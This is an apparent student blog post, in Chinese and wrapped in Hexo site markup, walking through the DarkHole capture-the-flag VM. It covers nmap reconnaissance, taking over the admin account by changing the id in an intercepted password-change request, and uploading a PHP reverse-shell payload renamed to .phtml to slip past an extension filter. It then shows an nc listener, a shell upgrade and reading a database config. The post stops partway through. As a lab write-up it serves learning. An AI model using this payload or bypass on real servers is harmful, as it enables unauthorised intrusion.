@@ -1,0 +1,1451 @@
+<!DOCTYPE HTML>
+<html lang="zh-CN">
+
+
+<head>
+    <meta charset="utf-8">
+    <meta name="keywords" content="darkhole渗透复现, Hexo">
+    <meta name="description" content="欢迎进行学术交流">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <meta name="renderer" content="webkit|ie-stand|ie-comp">
+    <meta name="mobile-web-app-capable" content="yes">
+    <meta name="format-detection" content="telephone=no">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+    <!-- Global site tag (gtag.js) - Google Analytics -->
+
+
+    <title>darkhole渗透复现 | Hexo</title>
+    <link rel="icon" type="image/png" href="/favicon.png">
+
+    <link rel="stylesheet" type="text/css" href="/libs/awesome/css/all.css">
+    <link rel="stylesheet" type="text/css" href="/libs/materialize/materialize.min.css">
+    <link rel="stylesheet" type="text/css" href="/libs/aos/aos.css">
+    <link rel="stylesheet" type="text/css" href="/libs/animate/animate.min.css">
+    <link rel="stylesheet" type="text/css" href="/libs/lightGallery/css/lightgallery.min.css">
+    <link rel="stylesheet" type="text/css" href="/css/matery.css">
+    <link rel="stylesheet" type="text/css" href="/css/my.css">
+
+    <script src="/libs/jquery/jquery.min.js"></script>
+
+<!-- hexo injector head_end start -->
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.30.0/themes/prism.css">
+<!-- hexo injector head_end end --><meta name="generator" content="Hexo 8.1.1"></head>
+
+
+
+
+<body>
+    <header class="navbar-fixed">
+    <nav id="headNav" class="bg-color nav-transparent">
+        <div id="navContainer" class="nav-wrapper container">
+            <div class="brand-logo">
+                <a href="/" class="waves-effect waves-light">
+                    
+                    <img src="/medias/logo.png" class="logo-img" alt="LOGO">
+                    
+                    <span class="logo-span">Hexo</span>
+                </a>
+            </div>
+            
+
+<a href="#" data-target="mobile-nav" class="sidenav-trigger button-collapse"><i class="fas fa-bars"></i></a>
+<ul class="right nav-menu">
+  
+  <li class="hide-on-med-and-down nav-item">
+    
+    <a href="/" class="waves-effect waves-light">
+      
+      <i class="fas fa-home" style="zoom: 0.6;"></i>
+      
+      <span>首页</span>
+    </a>
+    
+  </li>
+  
+  <li class="hide-on-med-and-down nav-item">
+    
+    <a href="/tags" class="waves-effect waves-light">
+      
+      <i class="fas fa-tags" style="zoom: 0.6;"></i>
+      
+      <span>标签</span>
+    </a>
+    
+  </li>
+  
+  <li class="hide-on-med-and-down nav-item">
+    
+    <a href="/categories" class="waves-effect waves-light">
+      
+      <i class="fas fa-bookmark" style="zoom: 0.6;"></i>
+      
+      <span>分类</span>
+    </a>
+    
+  </li>
+  
+  <li class="hide-on-med-and-down nav-item">
+    
+    <a href="/archives" class="waves-effect waves-light">
+      
+      <i class="fas fa-archive" style="zoom: 0.6;"></i>
+      
+      <span>归档</span>
+    </a>
+    
+  </li>
+  
+  <li class="hide-on-med-and-down nav-item">
+    
+    <a href="/about" class="waves-effect waves-light">
+      
+      <i class="fas fa-user-circle" style="zoom: 0.6;"></i>
+      
+      <span>关于</span>
+    </a>
+    
+  </li>
+  
+  <li class="hide-on-med-and-down nav-item">
+    
+    <a href="/contact" class="waves-effect waves-light">
+      
+      <i class="fas fa-comments" style="zoom: 0.6;"></i>
+      
+      <span>留言板</span>
+    </a>
+    
+  </li>
+  
+  <li class="hide-on-med-and-down nav-item">
+    
+    <a href="/friends" class="waves-effect waves-light">
+      
+      <i class="fas fa-address-book" style="zoom: 0.6;"></i>
+      
+      <span>友情链接</span>
+    </a>
+    
+  </li>
+  
+  <li>
+    <a href="#searchModal" class="modal-trigger waves-effect waves-light">
+      <i id="searchIcon" class="fas fa-search" title="搜索" style="zoom: 0.85;"></i>
+    </a>
+  </li>
+</ul>
+
+
+<div id="mobile-nav" class="side-nav sidenav">
+
+    <div class="mobile-head bg-color">
+        
+        <img src="/medias/logo.png" class="logo-img circle responsive-img">
+        
+        <div class="logo-name">Hexo</div>
+        <div class="logo-desc">
+            
+            欢迎进行学术交流
+            
+        </div>
+    </div>
+
+    
+
+    <ul class="menu-list mobile-menu-list">
+        
+        <li class="m-nav-item">
+	  
+		<a href="/" class="waves-effect waves-light">
+			
+			    <i class="fa-fw fas fa-home"></i>
+			
+			首页
+		</a>
+          
+        </li>
+        
+        <li class="m-nav-item">
+	  
+		<a href="/tags" class="waves-effect waves-light">
+			
+			    <i class="fa-fw fas fa-tags"></i>
+			
+			标签
+		</a>
+          
+        </li>
+        
+        <li class="m-nav-item">
+	  
+		<a href="/categories" class="waves-effect waves-light">
+			
+			    <i class="fa-fw fas fa-bookmark"></i>
+			
+			分类
+		</a>
+          
+        </li>
+        
+        <li class="m-nav-item">
+	  
+		<a href="/archives" class="waves-effect waves-light">
+			
+			    <i class="fa-fw fas fa-archive"></i>
+			
+			归档
+		</a>
+          
+        </li>
+        
+        <li class="m-nav-item">
+	  
+		<a href="/about" class="waves-effect waves-light">
+			
+			    <i class="fa-fw fas fa-user-circle"></i>
+			
+			关于
+		</a>
+          
+        </li>
+        
+        <li class="m-nav-item">
+	  
+		<a href="/contact" class="waves-effect waves-light">
+			
+			    <i class="fa-fw fas fa-comments"></i>
+			
+			留言板
+		</a>
+          
+        </li>
+        
+        <li class="m-nav-item">
+	  
+		<a href="/friends" class="waves-effect waves-light">
+			
+			    <i class="fa-fw fas fa-address-book"></i>
+			
+			友情链接
+		</a>
+          
+        </li>
+        
+        
+        <li><div class="divider"></div></li>
+        <li>
+            <a href="https://github.com/blinkfox/hexo-theme-matery" class="waves-effect waves-light" target="_blank">
+                <i class="fab fa-github-square fa-fw"></i>Fork Me
+            </a>
+        </li>
+        
+    </ul>
+</div>
+
+
+        </div>
+
+        
+            <style>
+    .nav-transparent .github-corner {
+        display: none !important;
+    }
+
+    .github-corner {
+        position: absolute;
+        z-index: 10;
+        top: 0;
+        right: 0;
+        border: 0;
+        transform: scale(1.1);
+    }
+
+    .github-corner svg {
+        color: #0f9d58;
+        fill: #fff;
+        height: 64px;
+        width: 64px;
+    }
+
+    .github-corner:hover .octo-arm {
+        animation: a 0.56s ease-in-out;
+    }
+
+    .github-corner .octo-arm {
+        animation: none;
+    }
+
+    @keyframes a {
+        0%,
+        to {
+            transform: rotate(0);
+        }
+        20%,
+        60% {
+            transform: rotate(-25deg);
+        }
+        40%,
+        80% {
+            transform: rotate(10deg);
+        }
+    }
+</style>
+
+<a href="https://github.com/blinkfox/hexo-theme-matery" class="github-corner tooltipped hide-on-med-and-down" target="_blank"
+   data-tooltip="Fork Me" data-position="left" data-delay="50">
+    <svg viewBox="0 0 250 250" aria-hidden="true">
+        <path d="M0,0 L115,115 L130,115 L142,142 L250,250 L250,0 Z"></path>
+        <path d="M128.3,109.0 C113.8,99.7 119.0,89.6 119.0,89.6 C122.0,82.7 120.5,78.6 120.5,78.6 C119.2,72.0 123.4,76.3 123.4,76.3 C127.3,80.9 125.5,87.3 125.5,87.3 C122.9,97.6 130.6,101.9 134.4,103.2"
+              fill="currentColor" style="transform-origin: 130px 106px;" class="octo-arm"></path>
+        <path d="M115.0,115.0 C114.9,115.1 118.7,116.5 119.8,115.4 L133.7,101.6 C136.9,99.2 139.9,98.4 142.2,98.6 C133.8,88.0 127.5,74.4 143.8,58.0 C148.5,53.4 154.0,51.2 159.7,51.0 C160.3,49.4 163.2,43.6 171.4,40.1 C171.4,40.1 176.1,42.5 178.8,56.2 C183.1,58.6 187.2,61.8 190.9,65.4 C194.5,69.0 197.7,73.2 200.1,77.6 C213.8,80.2 216.3,84.9 216.3,84.9 C212.7,93.1 206.9,96.0 205.4,96.6 C205.1,102.4 203.0,107.8 198.3,112.5 C181.9,128.9 168.3,122.5 157.7,114.1 C157.9,116.9 156.7,120.9 152.7,124.9 L141.0,136.5 C139.8,137.7 141.6,141.9 141.8,141.8 Z"
+              fill="currentColor" class="octo-body"></path>
+    </svg>
+</a>
+        
+    </nav>
+
+</header>
+
+    
+
+
+
+<div class="bg-cover pd-header post-cover" style="background-image: url('/medias/featureimages/17.jpg')">
+    <div class="container" style="right: 0px;left: 0px;">
+        <div class="row">
+            <div class="col s12 m12 l12">
+                <div class="brand">
+                    <h1 class="description center-align post-title">darkhole渗透复现</h1>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+
+
+
+<main class="post-container content">
+
+    
+    <link rel="stylesheet" href="/libs/tocbot/tocbot.css">
+<style>
+    #articleContent h1::before,
+    #articleContent h2::before,
+    #articleContent h3::before,
+    #articleContent h4::before,
+    #articleContent h5::before,
+    #articleContent h6::before {
+        display: block;
+        content: " ";
+        height: 100px;
+        margin-top: -100px;
+        visibility: hidden;
+    }
+
+    #articleContent :focus {
+        outline: none;
+    }
+
+    .toc-fixed {
+        position: fixed;
+        top: 64px;
+    }
+
+    .toc-widget {
+        width: 345px;
+        padding-left: 20px;
+    }
+
+    .toc-widget .toc-title {
+        padding: 35px 0 15px 17px;
+        font-size: 1.5rem;
+        font-weight: bold;
+        line-height: 1.5rem;
+    }
+
+    .toc-widget ol {
+        padding: 0;
+        list-style: none;
+    }
+
+    #toc-content {
+        padding-bottom: 30px;
+        overflow: auto;
+    }
+
+    #toc-content ol {
+        padding-left: 10px;
+    }
+
+    #toc-content ol li {
+        padding-left: 10px;
+    }
+
+    #toc-content .toc-link:hover {
+        color: #42b983;
+        font-weight: 700;
+        text-decoration: underline;
+    }
+
+    #toc-content .toc-link::before {
+        background-color: transparent;
+        max-height: 25px;
+
+        position: absolute;
+        right: 23.5vw;
+        display: block;
+    }
+
+    #toc-content .is-active-link {
+        color: #42b983;
+    }
+
+    #floating-toc-btn {
+        position: fixed;
+        right: 15px;
+        bottom: 76px;
+        padding-top: 15px;
+        margin-bottom: 0;
+        z-index: 998;
+    }
+
+    #floating-toc-btn .btn-floating {
+        width: 48px;
+        height: 48px;
+    }
+
+    #floating-toc-btn .btn-floating i {
+        line-height: 48px;
+        font-size: 1.4rem;
+    }
+</style>
+<div class="row">
+    <div id="main-content" class="col s12 m12 l9">
+        <!-- 文章内容详情 -->
+<div id="artDetail">
+    <div class="card">
+        <div class="card-content article-info">
+            <div class="row tag-cate">
+                <div class="col s7">
+                    
+                          <div class="article-tag">
+                            <span class="chip bg-color">无标签</span>
+                          </div>
+                    
+                </div>
+                <div class="col s5 right-align">
+                    
+                </div>
+            </div>
+
+            <div class="post-info">
+                
+                <div class="post-date info-break-policy">
+                    <i class="far fa-calendar-minus fa-fw"></i>发布日期:&nbsp;&nbsp;
+                    2025-11-17
+                </div>
+                
+
+                
+
+                
+
+                
+
+                
+            </div>
+        </div>
+        <hr class="clearfix">
+
+        
+
+        
+
+        <div class="card-content article-card-content">
+            <div id="articleContent">
+                <p> -来完成网安信息安全的作业了</p>
+<h2 id="环境部署"><a href="#环境部署" class="headerlink" title="环境部署"></a>环境部署</h2><p> 需要下载好darkhole部署到VMware里，并且下载好能连网的Kali<br> <img src="/picture/1.h.png"><br> 接着我们打开终端，，输入terminator,打开，接着按ctrl+shift+o，会上下分屏，再按ctrl+shift+e会左右分屏，我们将终端分成四个，方便后续操作，如果想放大任意一个按ctrl+shift+z。(同时用ctrl+shift++号，是放大终端)。<br> <img src="/picture/2.h.png"><br> 然后我们的准备工作完成。</p>
+<h2 id="信息获取"><a href="#信息获取" class="headerlink" title="信息获取"></a>信息获取</h2><p> 查看自己kali网络内部署的主机,即自己的主机ip：<br> <pre class="line-numbers language-bash" data-language="bash"><code class="language-bash"><span class="token function">ip</span> a<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre><br> 有人kali刚安装，没有联网，或者别的，比如遇到我下面这个情况，并没有显示IPV4的地址，本质还是联网有问题。<br> <img src="/picture/3.h.png"><br> 那我来提供一下我这个问题的解决方法<br> 首先win+r，输入services.msc，检查宿主机虚拟网络 DHCP 服务，让它们运行，我是由于设置成了手动，没有启动，导致网络部署不完整，如果遇到问题可以看一下是不是没开这个。<br> <img src="/picture/4.h.png"><br> 接着来完成，我们得到本机ip是192.168.52.129&#x2F;24,&#x2F;24是指的本机的网段<br> <pre class="line-numbers language-bash" data-language="bash"><code class="language-bash"> ┌──<span class="token punctuation">(</span>kali㉿kali<span class="token punctuation">)</span>-<span class="token punctuation">[</span>~<span class="token punctuation">]</span>
+└─$ <span class="token function">sudo</span> nmap <span class="token parameter variable">-sn</span> <span class="token number">192.168</span>.52.129
+<span class="token punctuation">[</span>sudo<span class="token punctuation">]</span> password <span class="token keyword">for</span> kali: 
+Starting Nmap <span class="token number">7.98</span> <span class="token punctuation">(</span> https://nmap.org <span class="token punctuation">)</span> at <span class="token number">2026</span>-11-27 00:34 <span class="token parameter variable">-0500</span>
+Nmap scan report <span class="token keyword">for</span> <span class="token number">192.168</span>.52.129
+Host is up.
+Nmap done: <span class="token number">1</span> IP address <span class="token punctuation">(</span><span class="token number">1</span> <span class="token function">host</span> up<span class="token punctuation">)</span> scanned <span class="token keyword">in</span> <span class="token number">2.51</span> seconds
+                                                                              
+┌──<span class="token punctuation">(</span>kali㉿kali<span class="token punctuation">)</span>-<span class="token punctuation">[</span>~<span class="token punctuation">]</span>
+└─$ <span class="token function">sudo</span> nmap <span class="token parameter variable">-sn</span> <span class="token number">192.168</span>.52.129/24
+Starting Nmap <span class="token number">7.98</span> <span class="token punctuation">(</span> https://nmap.org <span class="token punctuation">)</span> at <span class="token number">2026</span>-11-27 00:35 <span class="token parameter variable">-0500</span>
+Nmap scan report <span class="token keyword">for</span> <span class="token number">192.168</span>.52.1
+Host is up <span class="token punctuation">(</span><span class="token number">0</span>.00086s latency<span class="token punctuation">)</span>.
+MAC Address: 00:50:56:E1:B3:F6 <span class="token punctuation">(</span>VMware<span class="token punctuation">)</span>
+Nmap scan report <span class="token keyword">for</span> <span class="token number">192.168</span>.52.2
+Host is up <span class="token punctuation">(</span><span class="token number">0</span>.00072s latency<span class="token punctuation">)</span>.
+MAC Address: 00:50:56:C0:00:08 <span class="token punctuation">(</span>VMware<span class="token punctuation">)</span>
+Nmap scan report <span class="token keyword">for</span> <span class="token number">192.168</span>.52.130
+Host is up <span class="token punctuation">(</span><span class="token number">0</span>.0015s latency<span class="token punctuation">)</span>.
+MAC Address: 00:0C:29:01:3D:A5 <span class="token punctuation">(</span>VMware<span class="token punctuation">)</span>
+Nmap scan report <span class="token keyword">for</span> <span class="token number">192.168</span>.52.254
+Host is up <span class="token punctuation">(</span><span class="token number">0</span>.00055s latency<span class="token punctuation">)</span>.
+MAC Address: 00:50:56:F5:BA:B7 <span class="token punctuation">(</span>VMware<span class="token punctuation">)</span>
+Nmap scan report <span class="token keyword">for</span> <span class="token number">192.168</span>.52.129
+Host is up.
+Nmap done: <span class="token number">256</span> IP addresses <span class="token punctuation">(</span><span class="token number">5</span> hosts up<span class="token punctuation">)</span> scanned <span class="token keyword">in</span> <span class="token number">8.03</span> seconds<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre><br>可以看到加上网段扫描和不加网段扫描的结果完全不同，加上网段&#x2F;24相当于扫描这个网段上的所有，而只有网络地址的话，只是精准的看某一个，由于我们部署了darkhole,所以我们需要这样去找它的网，我熟悉我电脑，锁定192.168.52.130是新加的。<br>注意，必须是桥接(VMnet8)才能在同一个网段被扫描出，需要手动改。</p>
+<p>下面是要求nmap每秒至少发送 10,000 个探测包对192.168.52.130进行TCP协议扫描。</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">┌──<span class="token punctuation">(</span>kali㉿kali<span class="token punctuation">)</span>-<span class="token punctuation">[</span>~<span class="token punctuation">]</span>
+└─$ <span class="token function">sudo</span> nmap --min-rate <span class="token number">10000</span> <span class="token number">192.168</span>.52.130
+<span class="token punctuation">[</span>sudo<span class="token punctuation">]</span> password <span class="token keyword">for</span> kali: 
+Starting Nmap <span class="token number">7.98</span> <span class="token punctuation">(</span> https://nmap.org <span class="token punctuation">)</span> at <span class="token number">2026</span>-11-27 00:56 <span class="token parameter variable">-0500</span>
+Nmap scan report <span class="token keyword">for</span> <span class="token number">192.168</span>.52.130
+Host is up <span class="token punctuation">(</span><span class="token number">0</span>.0015s latency<span class="token punctuation">)</span>.
+Not shown: <span class="token number">998</span> closed tcp ports <span class="token punctuation">(</span>reset<span class="token punctuation">)</span>
+PORT   STATE SERVICE
+<span class="token number">22</span>/tcp <span class="token function">open</span>  <span class="token function">ssh</span>
+<span class="token number">80</span>/tcp <span class="token function">open</span>  http
+MAC Address: 00:0C:29:01:3D:A5 <span class="token punctuation">(</span>VMware<span class="token punctuation">)</span>
+
+Nmap done: <span class="token number">1</span> IP address <span class="token punctuation">(</span><span class="token number">1</span> <span class="token function">host</span> up<span class="token punctuation">)</span> scanned <span class="token keyword">in</span> <span class="token number">2.93</span> seconds<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>得到开放端口两个，一个ssh协议，一个http协议，说明这台机器上可能运行着一个网页或 Web 应用<br>我们接着来对开放的端口进行跟细致的扫描：</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">┌──<span class="token punctuation">(</span>kali㉿kali<span class="token punctuation">)</span>-<span class="token punctuation">[</span>~<span class="token punctuation">]</span>
+└─$ <span class="token function">sudo</span> nmap <span class="token parameter variable">-sT</span> <span class="token parameter variable">-sV</span> <span class="token parameter variable">-sC</span> <span class="token parameter variable">-O</span>  -p22,80,90 <span class="token number">192.168</span>.52.130
+<span class="token punctuation">[</span>sudo<span class="token punctuation">]</span> password <span class="token keyword">for</span> kali: 
+Starting Nmap <span class="token number">7.98</span> <span class="token punctuation">(</span> https://nmap.org <span class="token punctuation">)</span> at <span class="token number">2026</span>-11-27 01:03 <span class="token parameter variable">-0500</span>
+Nmap scan report <span class="token keyword">for</span> <span class="token number">192.168</span>.52.130
+Host is up <span class="token punctuation">(</span><span class="token number">0</span>.0016s latency<span class="token punctuation">)</span>.
+
+PORT   STATE  SERVICE VERSION
+<span class="token number">22</span>/tcp <span class="token function">open</span>   <span class="token function">ssh</span>     OpenSSH <span class="token number">8</span>.2p1 Ubuntu 4ubuntu0.2 <span class="token punctuation">(</span>Ubuntu Linux<span class="token punctuation">;</span> protocol <span class="token number">2.0</span><span class="token punctuation">)</span>
+<span class="token operator">|</span> ssh-hostkey: 
+<span class="token operator">|</span>   <span class="token number">3072</span> e4:50:d9:50:5d:91:30:50:e9:b5:7d:ca:b0:51:db:74 <span class="token punctuation">(</span>RSA<span class="token punctuation">)</span>
+<span class="token operator">|</span>   <span class="token number">256</span> <span class="token number">73</span>:0c:76:86:60:63:06:00:21:c2:36:20:3b:99:c1:f7 <span class="token punctuation">(</span>ECDSA<span class="token punctuation">)</span>
+<span class="token operator">|</span>_  <span class="token number">256</span> <span class="token number">54</span>:53:4c:3f:4f:3a:26:f6:02:aa:9a:24:ea:1b:92:8c <span class="token punctuation">(</span>ED25519<span class="token punctuation">)</span>
+<span class="token number">80</span>/tcp <span class="token function">open</span>   http    Apache httpd <span class="token number">2.4</span>.41 <span class="token variable"><span class="token punctuation">((</span>Ubuntu<span class="token punctuation">))</span></span>
+<span class="token operator">|</span>_http-title: DarkHole
+<span class="token operator">|</span>_http-server-header: Apache/2.4.41 <span class="token punctuation">(</span>Ubuntu<span class="token punctuation">)</span>
+<span class="token operator">|</span> http-cookie-flags: 
+<span class="token operator">|</span>   /: 
+<span class="token operator">|</span>     PHPSESSID: 
+<span class="token operator">|</span>_      httponly flag not <span class="token builtin class-name">set</span>
+<span class="token number">90</span>/tcp closed dnsix
+MAC Address: 00:0C:29:01:3D:A5 <span class="token punctuation">(</span>VMware<span class="token punctuation">)</span>
+Device type: general purpose
+Running: Linux <span class="token number">4</span>.X<span class="token operator">|</span><span class="token number">5</span>.X
+OS CPE: cpe:/o:linux:linux_kernel:4 cpe:/o:linux:linux_kernel:5
+OS details: Linux <span class="token number">4.15</span> - <span class="token number">5.19</span>, OpenWrt <span class="token number">21.02</span> <span class="token punctuation">(</span>Linux <span class="token number">5.4</span><span class="token punctuation">)</span>
+Network Distance: <span class="token number">1</span> hop
+Service Info: OS: Linux<span class="token punctuation">;</span> CPE: cpe:/o:linux:linux_kernel
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ <span class="token builtin class-name">.</span>
+Nmap done: <span class="token number">1</span> IP address <span class="token punctuation">(</span><span class="token number">1</span> <span class="token function">host</span> up<span class="token punctuation">)</span> scanned <span class="token keyword">in</span> <span class="token number">11.36</span> seconds<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>这次扫描在上一轮的基础上加入了 -sT（完整 TCP 连接扫描）、-sV（探测服务及版本）、-sC（运行默认 NSE 脚本）和 -O（操作系统指纹识别），只针对 22,80,90 三个端口，拿到了系统发行版、具体软件版本、Web 标题&#x2F;Cookie 特征和系统内核推测等关键信息。<br>最有价值，我们最感兴趣的是80端口，apache是页面的架构，我们直接在浏览器里打开<a target="_blank" rel="noopener" href="http://192.168.52.130/,%E4%B8%8D%E5%90%8C%E6%9C%BA%E5%AD%90%E9%83%A8%E7%BD%B2%E7%9A%84%E7%8E%8B%E8%80%85%E5%8F%AF%E8%83%BD%E4%B8%8D%E5%90%8C">http://192.168.52.130/,不同机子部署的王者可能不同</a><br><img src="/picture/5.h.png"><br>点viewdetails不予反馈，但login可以，进去有注册页面，我们随便注册一个，进去后发现有修改密码的功能，这个功能熟悉阿，做多了渗透的题，一般就和抓包有关<br><img src="/picture/6.h.png"><br><img src="/picture/7.h.png"><br>且我们观察的url这一栏，?id&#x3D;2这以为着刚刚注册的用户被分配到id&#x3D;2，那这种套路，意味着id为1是管理员用户，我们可以合理怀疑。<br><img src="/picture/8.h.png"><br>成功被阻止，只好祭出我们的抓包能力，打开yakit,点击新建临时项目+面配置启动+打开内置浏览器，输入我们的网址。<br>然后回到yakit里面点手动劫持，修改密码为123，按后回到yakit,我们把id改为1，再全部手动放行<br><img src="/picture/9.h.png"><br><img src="/picture/10.h.png"><br>显示为200，成功响应，但是我们只把id为1的用户密码为123，但我们不知道用户名，只能进行字典爆破，我们登出，然后用户名和密码随便填一个，在yakit里面找到这条消息，点fuzz,进入重新发包的地方，我们把密码改为123，用户名用yakit内置的字典（选中用户名后面的输入，双击，有插入标签，再选插入字典，选user）。<br><img src="/picture/11.h.png"><br>发送完我们观察，发现在众多的200响应码中，admin为302，302响应码意味着重定向，一般登录成功后会被重定向到后台管理页面，即意味着登录成功，自动跳转。<br><img src="/picture/12.h.png"><br>进入后发现有上传功能，且url里面有php,告诉我们为php架构，我们准备一个反弹shell的php文件：</p>
+<pre class="line-numbers language-phtml" data-language="phtml"><code class="language-phtml">&lt;?php exec(&quot;&#x2F;bin&#x2F;bash -c &#39;bash -i &gt; &#x2F;dev&#x2F;tcp&#x2F;192.168.52.129&#x2F;9001 0&gt;&amp;1&#39;&quot;);?&gt;<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p>此处9001端口是可以任意指定的，192.168.52.129是kali的IP地址<br><img src="/picture/13.h.png"><br>上传后发现有文件后缀名检测，我们需要验证黑名单和白名单<br>白名单（Whitelist &#x2F; Allowlist）：默认拒绝一切，只放行名单里明确批准的对象——“没说是好的，就是禁止的”。<br>黑名单（Blacklist &#x2F; Denylist）：默认允许一切，只拦截名单里明确禁止的对象——“没说是坏的，就是放行的”。<br>那么去yakit把随便上传的图片后缀改成txt,验证是只能上传它允许的这三种还是别的也可以，验证后，发现是可以用txt后缀的。<br><img src="/picture/14.h.jpg"><br>我们想要运行php文件，后缀名除了php还要别的，问了一下ai,可以用哪些替代，不过最后还是选用最稳妥的phtml<br><img src="/picture/15.h.png"><br>改完后缀，在我们上传这个文件前，我们需要回到我们kali攻击机里去监听9001端口<br><img src="/picture/16.h.png"></p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash"><span class="token function">nc</span> <span class="token parameter variable">-lvnp</span> <span class="token number">9001</span><span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p>我们上传文件，记得上传完文件，并不等于执行了文件，需要再点击一下蓝色的file,相当于点开代码，才会触发执行，点击完，发现网页上面在转圈，此时回到kali,发现已经有内容，我们已经成功获得反弹交互shall，测试一下，觉得交互性差，我们可以使用python3的工具包</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">python3 <span class="token parameter variable">-c</span> <span class="token string">'import pty;pty.spawn("/bin/bash")'</span><span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p>我们在这个下面进行搜索信息，当你用ls -la后，不知道显示的是文件还是文件夹时，可以用file +名字，看它是什么类型的</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">www-data@darkhole:/var/www/html$ <span class="token function">ls</span> <span class="token parameter variable">-la</span>
+<span class="token function">ls</span> <span class="token parameter variable">-la</span>
+total <span class="token number">48</span>
+drwxrwxrwx <span class="token number">6</span> root root <span class="token number">4096</span> Jul <span class="token number">18</span>  <span class="token number">2021</span> <span class="token builtin class-name">.</span>
+drwxr-xr-x <span class="token number">3</span> root root <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> <span class="token punctuation">..</span>
+drwxrwxrwx <span class="token number">2</span> root root <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> config
+drwxrwxrwx <span class="token number">2</span> root root <span class="token number">4096</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> css
+<span class="token parameter variable">-rwxrwxrwx</span> <span class="token number">1</span> root root <span class="token number">4706</span> Jul <span class="token number">18</span>  <span class="token number">2021</span> dashboard.php
+<span class="token parameter variable">-rwxrwxrwx</span> <span class="token number">1</span> root root <span class="token number">1229</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> index.php
+drwxrwxrwx <span class="token number">2</span> root root <span class="token number">4096</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> js
+<span class="token parameter variable">-rwxrwxrwx</span> <span class="token number">1</span> root root <span class="token number">3140</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> login.php
+<span class="token parameter variable">-rwxrwxrwx</span> <span class="token number">1</span> root root  <span class="token number">196</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> logout.php
+<span class="token parameter variable">-rwxrwxrwx</span> <span class="token number">1</span> root root <span class="token number">3746</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> register.php
+drwxrwxrwx <span class="token number">2</span> root root <span class="token number">4096</span> Nov  <span class="token number">6</span> 07:11 upload
+www-data@darkhole:/var/www/html$ <span class="token function">file</span> config
+<span class="token function">file</span> config
+config: directory
+www-data@darkhole:/var/www/html$ <span class="token builtin class-name">cd</span> config
+<span class="token builtin class-name">cd</span> config
+www-data@darkhole:/var/www/html/config$ <span class="token function">ls</span> <span class="token parameter variable">-ls</span>
+<span class="token function">ls</span> <span class="token parameter variable">-ls</span>
+total <span class="token number">4</span>
+<span class="token number">4</span> <span class="token parameter variable">-rwxrwxrwx</span> <span class="token number">1</span> root root <span class="token number">69</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> database.php
+www-data@darkhole:/var/www/html/config$ <span class="token function">ls</span> <span class="token parameter variable">-la</span>
+<span class="token function">ls</span> <span class="token parameter variable">-la</span>
+total <span class="token number">12</span>
+drwxrwxrwx <span class="token number">2</span> root root <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> <span class="token builtin class-name">.</span>
+drwxrwxrwx <span class="token number">6</span> root root <span class="token number">4096</span> Jul <span class="token number">18</span>  <span class="token number">2021</span> <span class="token punctuation">..</span>
+<span class="token parameter variable">-rwxrwxrwx</span> <span class="token number">1</span> root root   <span class="token number">69</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> database.php
+www-data@darkhole:/var/www/html/config$ <span class="token function">cat</span> database.php
+<span class="token function">cat</span> database.php
+<span class="token operator">&lt;</span>?php
+<span class="token variable">$connect</span> <span class="token operator">=</span> new mysqli<span class="token punctuation">(</span><span class="token string">"localhost"</span>,<span class="token string">'john'</span>,<span class="token string">'john'</span>,<span class="token string">'darkhole'</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+www-data@darkhole:/var/www/html/config$ <span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>我们得知john是一个用户，没有得到别的有效信息，再回到上一级，进入www&#x2F;目录下，ls -la后发现darkhole.sql,这个肯定是我们感兴趣的文件，cat看看。</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">www-data@darkhole:/var/www/html$ <span class="token builtin class-name">cd</span> <span class="token punctuation">..</span>
+<span class="token builtin class-name">cd</span> <span class="token punctuation">..</span>
+www-data@darkhole:/var/www$ <span class="token function">ls</span> <span class="token parameter variable">-la</span>
+<span class="token function">ls</span> <span class="token parameter variable">-la</span>
+total <span class="token number">16</span>
